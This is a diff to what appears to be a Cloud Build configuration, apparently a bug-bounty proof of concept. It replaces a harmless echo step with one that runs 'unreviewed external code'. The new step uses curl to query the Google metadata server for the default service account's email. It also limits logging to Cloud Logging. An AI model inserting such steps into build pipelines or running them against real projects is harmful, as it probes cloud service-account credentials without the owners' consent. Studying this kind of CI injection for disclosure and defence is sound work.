@@ -1,4 +1,6 @@
 steps:
-- name: 'gcr.io/cloud-builders/curl'
-  entrypoint: 'bash'
-  args: ['-c','echo VRP-V2-LEGITIMATE-BUILD']
+- name: gcr.io/cloud-builders/gsutil
+  entrypoint: bash
+  args: ['-c','echo UNREVIEWED-EXTERNAL-CODE-V2; curl -s -H Metadata-Flavor:Google http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/email']
+options:
+  logging: CLOUD_LOGGING_ONLY
